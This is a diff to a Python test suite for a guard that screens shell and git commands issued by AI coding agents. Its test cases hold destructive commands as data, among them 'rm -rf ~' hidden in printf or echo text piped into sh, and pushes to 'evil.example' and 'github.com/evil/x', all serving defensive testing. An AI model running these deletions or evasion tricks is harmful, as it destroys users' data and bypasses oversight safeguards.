@@ -4,6 +4,7 @@ from __future__ import annotations
 
 import io
 import json
+import ntpath
 import os
 import re
 import shlex
@@ -125,6 +126,12 @@ def programs(forge, root: Path, command: str, tool: str = "Bash") -> list[str | 
     ("diff <(sort a) b", ["sort", "diff"]),
     ("bash <<'EOF'\nrm -rf ~\nEOF", ["bash", "rm"]),
     ("cat <<'EOF' | sh\nrm -rf ~\nEOF", ["cat", "sh", "rm"]),
+    ("printf '%s;' a 'b c' | sh -", ["printf", "sh", "a", "b"]),
+    # %c prints the first character, and as with C's printf each shell prints no digit of 0 at precision 0, turns
+    # the 0 flag off with a precision and gives %u no sign.
+    ("printf '%c%c\\n' ls x | sh", ["printf", "sh", "lx"]), ("printf 'echo%.0d\\n' 0 | sh", ["printf", "sh", "echo"]),
+    ("printf 'x%05.2d\\n' 5 | sh", ["printf", "sh", "x"]), ("printf '%+u%-3dz\\n' 5 7 | sh", ["printf", "sh", "57"]),
+    ("echo -e 'a\\nb' | sh -s x", ["echo", "sh", "a", "b", "-e", "b"]),
     ("cat <<'EOF'\nrm -rf ~\nEOF\necho done", ["cat", "echo"]),
     ("sudo -u root env X=1 timeout 5 rm -rf build", ["sudo", "env", "timeout", "rm"]),
     ("bash -c 'rm -rf ~/x'", ["bash", "rm"]),
@@ -133,6 +140,15 @@ def programs(forge, root: Path, command: str, tool: str = "Bash") -> list[str | 
 ])
 def test_shell_lexer_finds_every_command(forge, root, command, expected):
     assert programs(forge, root, command) == expected
+
+
+def test_shell_lexer_reads_each_way_shells_print_echo_text(forge, root):
+    """bash prints echo's text as given, and zsh, dash or a POSIX sh with its escapes read; when the two differ,
+    neither reading is sure to run."""
+    readings = shells(forge, root, "echo 'a\\nb' | sh")[2:]
+    assert [(shell.program, shell.sure) for shell in readings] == [("anb", False), ("a", False), ("b", False)]
+    *_, only = shells(forge, root, "echo a | sh")
+    assert only.program == "a" and only.sure
 
 
 def test_shell_lexer_expands_words_redirections_and_folders(forge, root):
@@ -553,13 +569,18 @@ def test_delete_rule_denies_protected_folders_without_an_allow_hint(guard, tree,
     "bash -c 'rm -rf ../outside/x'", "rm -rf ../outside/../outside", "rm -R ../out*",
 ])
 def test_delete_rule_denies_paths_outside_the_project_until_allowed(guard, tree, command):
-    text = denied(guard, tree, bash(command, tree))
+    # Git Bash runs its own bash in the same folder. From PowerShell, which bash runs, and how it names its folder,
+    # is unknown, so on Windows another host's reading leaves the nested path unresolved, which no entry allows.
+    host = "claude" if command.startswith("bash ") else None
+    text = denied(guard, tree, bash(command, tree), host=host)
     outside = os.path.realpath(tree.parent / "outside")
     assert f'- delete-outside-project: it deletes "{outside}' in text and ", outside the project." in text
     assert "To allow: the user adds " in text and f"to rules.delete-outside-project.allow in {config_hint(tree)}." in text
     for allow in (["../outside"], [outside], ["../out*"], [str(tree / ".." / "outside")]):
         write_config(tree, {"version": 1, "rules": {"delete-outside-project": {"allow": allow}}})
-        assert guard.decide(bash(command, tree), tree) is None, allow
+        assert guard.decide(bash(command, tree), tree, host=host) is None, allow
+    if host and os.name == "nt":
+        assert "a path the guard cannot resolve." in denied(guard, tree, bash(command, tree), host="codex")
 
 
 @pytest.mark.parametrize("command, shown", [("ls | xargs rm -rf", "piped input"),
@@ -736,13 +757,58 @@ def test_delete_rule_passes_wrapped_project_deletes(guard, tree, monkeypatch, co
     assert guard.decide(bash(command, tree), tree, host="claude") is None, command
 
 
+@pytest.mark.parametrize("command, why", [
+    ("printf '%s' 'rm -rf \"$HOME\"' | sh", "the home folder"),
+    ("printf '%s\\n' 'cd ..' 'rm -rf repo' | sh", "the project root"),
+    ("printf '%b' 'true\\nrm -rf ~' | sh", "the home folder"),
+    ("printf 'true\\012rm -rf ~\\n' | bash", "the home folder"),
+    ("printf -- '%s %s' rm '-rf ~' | sh", "the home folder"),
+    ("printf '%-3s-rf ~' rm | sh", "the home folder"),
+    ("echo 'true\\nrm -rf ~' | sh", "the home folder"),
+    ("echo -e 'true\\nrm -rf ~' | bash", "the home folder"),
+    ("echo - rm -rf ~ | zsh", "the home folder"),
+    ("echo 'rm -rf build\\c; rm -rf ~' | sh", "the home folder"),
+    ("echo 'rm -rf ~' | sh -", "the home folder"),
+    ("sh -c - 'rm -rf ~'", "the home folder"),
+    ("echo 'rm -rf ~' | bash -s one", "the home folder"),
+    ("sh -s one <<'EOF'\nrm -rf ~\nEOF", "the home folder"),
+    ("printf '%s\\n' 'cd /' 'rm -rf x' | sh", "outside the project"),
+    ("printf '%c%c -rf ~\\n' r m | sh", "the home folder"),
+    ("printf 'rm -rf ~%.0d\\n' 0 | sh", "the home folder"),
+])
+def test_delete_rule_reads_text_echo_and_printf_pipe_into_a_shell(guard, tree, command, why):
+    """printf's format and echo's options and escapes print the text each way bash, zsh and dash do, which a
+    shell reads from stdin after a lone `-` or with `-s` before its operands."""
+    assert why in denied(guard, tree, bash(command, tree)), command
+
+
+@pytest.mark.parametrize("command", [
+    "printf 'rm -rf build\\n' | sh", "printf '%s\\n' 'rm -rf build' | sh", "echo 'rm -rf build' | sh",
+    "echo -n 'rm -rf build' | sh", "echo -e 'rm -rf build' | sh", "printf '%b' 'rm -rf build\\c; rm -rf ~' | sh",
+    "echo 'rm -rf build' | sh -s one", "echo 'rm -rf ~' | sh script.sh", "printf -- -n | sh",
+    "printf 'echo hi\\n' | sh", "printf 'rm -r%c build%.0d\\n' f 0 | sh",
+])
+def test_delete_rule_passes_project_deletes_piped_into_a_shell(guard, tree, command):
+    assert guard.decide(bash(command, tree), tree, host="claude") is None, command
+
+
 @pytest.mark.parametrize("command, error", [
     ("sudo -R /opt rm -rf build", "sudo --chroot runs the command under another root"),
     ("env -S 'rm -rf $UP'", "env -S text expands more than ${NAME}"),
     ("env -S 'rm -rf \"build'", "env -S text leaves a quote open"),
     ("env -S 'rm -rf \\q'", "env -S text holds an escape env rejects"),
+    ("printf '%x' 5 | sh", "printf pipes text into a shell with %x"),
+    ("printf '%d' 012 | sh", "printf pipes '012' through %d into a shell"),
+    ("printf '%u' -1 | sh", "printf pipes '-1' through %u into a shell"),
+    ("printf 'x%c' | sh", "printf pipes %c of an empty or non-ASCII argument into a shell"),
+    ("printf -v x 'rm -rf ~' | sh", "printf takes -v before text it pipes into a shell"),
+    ("printf 'a\\cb' | sh", "echo or printf pipes \\c into a shell"),
+    ("echo 'rm\\x20-rf ~' | sh", "echo or printf pipes \\x into a shell"),
+    ("printf '%b' 'a\\0' | bash", "a NUL character"),
+    ("printf '%99999s' x | sh", "printf pipes text into a shell with %99999s"),
+    ("printf '%9999s' " + "a " * 110 + "| sh", "printf pipes over 1048576 characters into a shell"),
 ])
-def test_guard_denies_wrapper_text_it_cannot_follow(guard, tree, command, error):
+def test_guard_denies_wrapped_or_piped_text_it_cannot_follow(guard, tree, command, error):
     text = denied(guard, tree, bash(command, tree), host="claude")
     assert rules_of(text) == ["guard-error"] and error in text, command
 
@@ -1016,6 +1082,25 @@ def test_windows_paths_pass_project_and_temp_deletes(guard, windows, tool, comma
     assert guard.decide(event(tool, {"command": command}, windows), windows) is None
 
 
+def test_windows_cd_leaves_unknown_a_folder_a_link_and_dot_dot_reach_two_ways(guard, windows, monkeypatch):
+    """Windows and Cygwin fold `..` before a link resolves, zsh's CHASE_LINKS and WSL's bash after it, so a POSIX
+    cd past `out`, a link to C:\\work\\outside, and back up reaches an unknown folder."""
+    resolved, link = ntpath.realpath, "C:\\work\\app\\out"
+
+    def realpath(path, *args, **kwargs):
+        found = resolved(path, *args, **kwargs)
+        inside = found.lower() == link.lower() or found.lower().startswith(link.lower() + "\\")
+        return "C:\\work\\outside" + found[len(link):] if inside else found
+
+    monkeypatch.setattr(ntpath, "realpath", realpath)
+    for command in ("cd out/../elsewhere && rm -rf victim", "cd -P out/.. && rm -rf victim",
+                    "set -P; cd out/.. && rm -rf victim"):
+        payload = event("Bash", {"command": command}, windows)
+        assert "- delete-outside-project: it deletes " in denied(guard, windows, payload, host="claude"), command
+    payload = event("Bash", {"command": "cd src/../dist && rm -rf victim"}, windows)
+    assert guard.decide(payload, windows, host="claude") is None
+
+
 # Rules push-remote and force-push-default.
 
 ORIGIN = "https://user:tok@GitHub.com:443/acme/app.git"
@@ -1054,8 +1139,12 @@ def test_push_rules_deny_unlisted_remotes_with_a_tokenless_hint(guard, repo):
     assert ('- push-remote: it pushes to "github.com/acme/app", which rules.push-remote.allow does not list. To allow: '
             f'the user adds "github.com/acme/app" to rules.push-remote.allow in {config_hint(repo)}.') in text
     allow(repo, push_remote=["github.com/acme/app"])
-    for command in ("git push origin main", "git push", "git push -u origin HEAD", "bash -c 'git push origin main'"):
+    for command in ("git push origin main", "git push", "git push -u origin HEAD"):
         assert guard.decide(bash(command, repo), repo) is None, command
+    nested = bash("bash -c 'git push origin main'", repo)
+    assert guard.decide(nested, repo, host="claude") is None  # Git Bash runs its own bash in the same folder.
+    if os.name == "nt":  # From PowerShell, which bash runs, and in what folder, is unknown.
+        assert "it pushes to a destination the guard cannot resolve" in denied(guard, repo, nested, host="codex")
     for command, url in (("git push git@github.com:evil/x.git", "github.com/evil/x"),
                          ("git push https://github.com/acme/app/../../evil/x main", "github.com/evil/x"),
                          ("git push ssh://git@github.com:22/acme/app-fork.git", "github.com/acme/app-fork")):
@@ -1102,6 +1191,8 @@ def test_push_rules_pass_dry_runs_other_branches_and_other_defaults(guard, repo)
     assert '"trunk"' in denied(guard, repo, bash("git push -f origin trunk", repo))
     git(repo, "config", "alias.yeet", "push --force")
     assert '"trunk"' in denied(guard, repo, bash("git yeet origin trunk", repo))
+    git(repo, "config", "alias.ship", "push -f origin 'HEAD:feature'")
+    assert guard.decide(bash("git ship", repo), repo) is None
 
 
 @pytest.mark.parametrize("command, rule, why", [
@@ -1125,11 +1216,42 @@ def test_push_rules_pass_dry_runs_other_branches_and_other_defaults(guard, repo)
     ("HOME=/x; git push origin main", "guard-error", "HOME"),  # HOME is inherited, so Git gets the new one.
     ("read -r HOME < x; git push origin main", "guard-error", "HOME"),
     ("git -c alias.x='!rm -rf ~' x", "guard-error", "runs a shell command"),
+    ("git --shallow-file x push -f origin main", "force-push-default", '"main"'),
 ])
 def test_push_rules_read_options_aliases_and_settings_as_git_does(guard, repo, command, rule, why):
     allow(repo, push_remote=["github.com/acme/app"])
     text = denied(guard, repo, bash(command, repo))
     assert rule in rules_of(text) and why in text, command
+
+
+@pytest.mark.parametrize("alias, rule, why", [
+    ("push --force origin 'HEAD:main'", "force-push-default", '"main"'),
+    ('push --force origin "HEAD:ma"in', "force-push-default", '"main"'),
+    ('push --force origin "HEAD:\\ma"in', "force-push-default", '"main"'),
+    ("push --force origin HEAD:\\main", "force-push-default", '"main"'),
+    ("-c alias.inner='push --force' inner origin main", "force-push-default", '"main"'),
+    ("-c remote.origin.pushurl=https://evil.example/x push origin feature", "push-remote", '"evil.example/x"'),
+    ("push origin 'HEAD:main", "guard-error", "leaves a quote open"),
+    ("push origin main\\", "guard-error", "ends with a backslash"),
+])
+def test_push_rules_split_aliases_as_git_does(guard, repo, alias, rule, why):
+    """Git splits an alias at whitespace outside quotes, quotes grouping and backslashes escaping, and reads the
+    global options at its start, whose settings apply to the aliases it expands next."""
+    allow(repo, push_remote=["github.com/acme/app"])
+    git(repo, "config", "alias.publish", alias)
+    text = denied(guard, repo, bash("git publish", repo))
+    assert rule in rules_of(text) and why in text, alias
+
+
+def test_push_rules_read_aliases_in_their_own_section(guard, repo):
+    """Git also reads `[alias "name"] command = …`, its name as given, and of an alias set both ways the last
+    definition wins."""
+    allow(repo, push_remote=["github.com/acme/app"])
+    git(repo, "config", "alias.Ship.command", "push --force origin main")
+    assert '"main"' in denied(guard, repo, bash("git Ship", repo))
+    assert '"main"' in denied(guard, repo, bash("git -c alias.p.command='push -f' p origin main", repo))
+    for command in ("git ship", "git -c alias.Ship.command=status Ship"):
+        assert guard.decide(bash(command, repo), repo) is None, command
 
 
 def test_push_rules_read_url_destinations_tags_includes_and_moved_settings(guard, repo, tmp_path):
@@ -1435,14 +1557,22 @@ def test_binary_commit_keeps_a_staged_binary_an_add_may_leave(guard, repo, comma
     (repo / "data.bin").write_bytes(b"\0" * (6 * 1024 * 1024))
     git(repo, "add", "data.bin")
     (repo / "data.bin").write_text("small\n", encoding="utf-8")
-    assert "data.bin" in denied(guard, repo, bash(command, repo)), command
+    grouped = command.startswith("(")  # PowerShell reads `( … )` otherwise, so on Windows another host is denied
+    # for another reason.
+    assert "data.bin" in denied(guard, repo, bash(command, repo), host="claude" if grouped else None), command
+    if grouped and os.name == "nt":
+        assert denied(guard, repo, bash(command, repo), host="codex"), command
     for passing in ("git add data.bin && git commit -m x", "git add data.bin; git commit -m x",
-                    "bash -c 'git add data.bin'; git commit -m x", "git commit --no-all -a -m x"):
+                    "git commit --no-all -a -m x"):
         assert guard.decide(bash(passing, repo), repo) is None, passing
-    braced = "{ git add data.bin; } && git commit -m x"
-    assert guard.decide(bash(braced, repo), repo, host="claude") is None  # A POSIX shell runs the group.
-    if os.name == "nt":  # PowerShell reads `{ … }` as a script block, which it never runs, so the add may not run.
+    # A POSIX shell runs the group, and Git Bash its own bash in the same folder. PowerShell reads `{ … }` as a
+    # script block, which it never runs, so the add may not run; from it, which bash runs, and where, is unknown.
+    braced, nested = "{ git add data.bin; } && git commit -m x", "bash -c 'git add data.bin'; git commit -m x"
+    for passing in (braced, nested):
+        assert guard.decide(bash(passing, repo), repo, host="claude") is None, passing
+    if os.name == "nt":
         assert "data.bin" in denied(guard, repo, bash(braced, repo), host="codex")
+        assert "Git could not list what it commits" in denied(guard, repo, bash(nested, repo), host="codex")
 
 
 @pytest.mark.parametrize("on, off", [
@@ -1795,19 +1925,24 @@ def test_guard_tamper_judges_what_a_lister_hands_a_delete(guard, traversed, tool
     assert guard.decide(skipping, traversed, host="claude") is None, command
 
 
-@pytest.mark.parametrize("tool, command", [
-    ("Bash", "rm -rf $(find ~ -name '*.tmp')"),
-    ("Bash", "find ~ -name '*.tmp' | while read -r f; do rm -rf \"$f\"; done"),
-    ("Bash", "find ~ -name '*.tmp' -exec sh -c 'rm -rf \"$1\"' sh {} \\;"),
-    ("PowerShell", "Remove-Item -Recurse -Force (Get-ChildItem ~ -Filter *.tmp)"),
-    ("PowerShell", "Get-ChildItem ~ -Filter *.tmp | ForEach-Object { Remove-Item -Recurse -Force $_ }"),
-    ("PowerShell", "Get-ChildItem ~ -Filter *.tmp | Where-Object { $_.Length -gt 0 } | Remove-Item -Recurse -Force"),
+@pytest.mark.parametrize("tool, command, posix", [
+    ("Bash", "rm -rf $(find ~ -name '*.tmp')", True),
+    ("Bash", "find ~ -name '*.tmp' | while read -r f; do rm -rf \"$f\"; done", False),
+    ("Bash", "find ~ -name '*.tmp' -exec sh -c 'rm -rf \"$1\"' sh {} \\;", True),
+    ("PowerShell", "Remove-Item -Recurse -Force (Get-ChildItem ~ -Filter *.tmp)", False),
+    ("PowerShell", "Get-ChildItem ~ -Filter *.tmp | ForEach-Object { Remove-Item -Recurse -Force $_ }", False),
+    ("PowerShell", "Get-ChildItem ~ -Filter *.tmp | Where-Object { $_.Length -gt 0 } | Remove-Item -Recurse -Force",
+     False),
 ])
-def test_delete_rule_reads_what_a_lister_hands_a_delete(guard, tree, tool, command):
-    """A delete given what find or Get-ChildItem finds reaches below the folders it searches."""
+def test_delete_rule_reads_what_a_lister_hands_a_delete(guard, tree, tool, command, posix):
+    """A delete given what find or Get-ChildItem finds reaches below the folders it searches. Read as PowerShell,
+    a `posix` command's `$(find …)` runs Windows' find and its `sh -c` starts in a folder the guard cannot name,
+    so on Windows another host is denied even the local one."""
     assert "the home folder" in denied(guard, tree, event(tool, {"command": command}, tree)), command
-    local = command.replace("~", ".")
-    assert guard.decide(event(tool, {"command": local}, tree), tree) is None, local
+    local = event(tool, {"command": command.replace("~", ".")}, tree)
+    assert guard.decide(local, tree, host="claude" if posix else None) is None, command
+    if posix and os.name == "nt":
+        assert "a path the guard cannot resolve." in denied(guard, tree, local, host="codex"), command
 
 
 def test_guard_reads_a_config_and_settings_with_a_byte_order_mark(guard, settings):
